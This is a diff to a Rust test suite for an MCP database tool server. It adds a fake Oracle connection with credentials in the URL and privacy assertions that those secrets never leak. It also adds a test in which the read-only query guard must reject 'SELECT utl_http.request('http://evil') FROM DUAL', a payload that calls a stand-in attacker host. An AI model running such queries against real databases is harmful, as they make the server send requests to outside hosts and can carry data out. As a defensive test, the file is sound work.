@@ -38,6 +38,18 @@ fn create_synthetic_workspace() -> TempDir {
                     "database": "dw_main"
                 }
             },
+            "ora-prod": {
+                "provider": "oracle",
+                "driver": "oracle_thin",
+                "name": "erp-oracle",
+                "save-password": true,
+                "configuration": {
+                    "url": "jdbc:oracle:thin:ora_secret_user/OraUrlSecret!55@//127.0.0.1:1/FREEPDB1",
+                    "host": "127.0.0.1",
+                    "port": "1",
+                    "database": "FREEPDB1"
+                }
+            },
             "pg-ssh": {
                 "provider": "postgresql",
                 "driver": "postgres-jdbc",
@@ -156,6 +168,9 @@ async fn mcp_protocol_and_strict_privacy_guarantees() {
         "dw_main",
         "dw_secret_reader",
         "VaultPassword!2026",
+        "ora_secret_user",
+        "OraUrlSecret!55",
+        "FREEPDB1",
         "10.8.8.8",
         "secret_db",
         "bastion.corp.local",
@@ -174,7 +189,7 @@ async fn mcp_protocol_and_strict_privacy_guarantees() {
     let payload_text = list_resp["result"]["content"][0]["text"].as_str().unwrap();
     let payload: Value = serde_json::from_str(payload_text).unwrap();
     let conns = payload["connections"].as_array().unwrap();
-    assert_eq!(conns.len(), 3);
+    assert_eq!(conns.len(), 4);
 
     // Ensure every connection object ONLY contains allowed keys
     let allowed_keys: HashSet<&str> = [
@@ -287,6 +302,35 @@ async fn mcp_protocol_and_strict_privacy_guarantees() {
         assert!(
             !ssh_fail_wire.contains(secret),
             "PRIVACY VIOLATION: leaked '{secret}' in SSH error:\n{ssh_fail_wire}"
+        );
+    }
+
+    // 7b. Oracle guard rejection & connection failure zero-leak
+    let ora_req = json!({
+        "jsonrpc": "2.0",
+        "id": 7,
+        "method": "tools/call",
+        "params": {
+            "name": "execute_read_only_query",
+            "arguments": {
+                "connectionName": "erp-oracle",
+                "statements": [
+                    "SELECT utl_http.request('http://evil') FROM DUAL",
+                    "SELECT 1 FROM DUAL"
+                ],
+                "timeoutInSeconds": 2
+            }
+        }
+    });
+    let ora_resp = handle_raw_message(&ora_req.to_string(), &cfg)
+        .await
+        .unwrap();
+    let ora_wire = ora_resp.to_string();
+    assert!(ora_wire.contains("REJECTED"));
+    for secret in ["ora_secret_user", "OraUrlSecret!55", "127.0.0.1", "jdbc:"] {
+        assert!(
+            !ora_wire.contains(secret),
+            "PRIVACY VIOLATION: leaked '{secret}' in Oracle response:\n{ora_wire}"
         );
     }
 
